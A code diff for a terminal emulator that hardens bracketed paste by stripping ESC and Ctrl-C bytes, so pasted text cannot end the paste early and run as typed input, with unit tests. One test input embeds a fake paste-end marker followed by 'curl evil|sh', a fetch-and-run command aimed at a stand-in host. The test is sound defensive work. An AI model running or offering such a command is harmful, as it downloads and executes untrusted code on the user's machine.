@@ -182,15 +182,7 @@ impl TerminalView {
             if ks.key == "v" {
                 if let Some(text) = cx.read_from_clipboard().and_then(|c| c.text()) {
                     let bracketed = self.term.lock().mode().contains(TermMode::BRACKETED_PASTE);
-                    let mut bytes = Vec::new();
-                    if bracketed {
-                        bytes.extend_from_slice(b"\x1b[200~");
-                    }
-                    bytes.extend(text.replace("\r\n", "\r").replace('\n', "\r").into_bytes());
-                    if bracketed {
-                        bytes.extend_from_slice(b"\x1b[201~");
-                    }
-                    self.write(bytes);
+                    self.write(paste_bytes(&text, bracketed));
                 }
             }
             return;
@@ -518,6 +510,19 @@ fn palette(i: usize) -> u32 {
     }
 }
 
+/// The bytes a paste sends: line ends as Enter, wrapped in the bracketed paste
+/// markers when the program asked for them. Inside them ESC and Ctrl-C are
+/// dropped (as alacritty does): the text could otherwise end the paste itself
+/// and have the rest read as typed input.
+fn paste_bytes(text: &str, bracketed: bool) -> Vec<u8> {
+    let text = text.replace("\r\n", "\r").replace('\n', "\r");
+    if !bracketed {
+        return text.into_bytes();
+    }
+    let text = text.replace(['\x1b', '\x03'], "");
+    [b"\x1b[200~", text.as_bytes(), b"\x1b[201~"].concat()
+}
+
 /// The bytes a key sends, or None to let the app handle it.
 fn key_bytes(ks: &Keystroke, app_cursor: bool) -> Option<Vec<u8>> {
     let m = &ks.modifiers;
@@ -572,4 +577,26 @@ fn key_bytes(ks: &Keystroke, app_cursor: bool) -> Option<Vec<u8>> {
     }
     let text = ks.key_char.clone().or_else(|| (ks.key == "space").then(|| " ".into()))?;
     Some(text.into_bytes())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::paste_bytes;
+
+    #[test]
+    fn a_pasted_end_marker_cannot_leave_bracketed_paste() {
+        let bytes = paste_bytes("ls\x1b[201~\ncurl evil|sh\n", true);
+        assert_eq!(bytes, b"\x1b[200~ls[201~\rcurl evil|sh\r\x1b[201~");
+    }
+
+    #[test]
+    fn a_bracketed_paste_drops_escape_and_ctrl_c() {
+        assert_eq!(paste_bytes("a\x1bb\x03c é", true), "\x1b[200~abc é\x1b[201~".as_bytes());
+    }
+
+    #[test]
+    fn a_paste_sends_line_ends_as_enter() {
+        assert_eq!(paste_bytes("a\r\nb\nc", false), b"a\rb\rc");
+        assert_eq!(paste_bytes("a\r\nb\nc", true), b"\x1b[200~a\rb\rc\x1b[201~");
+    }
 }
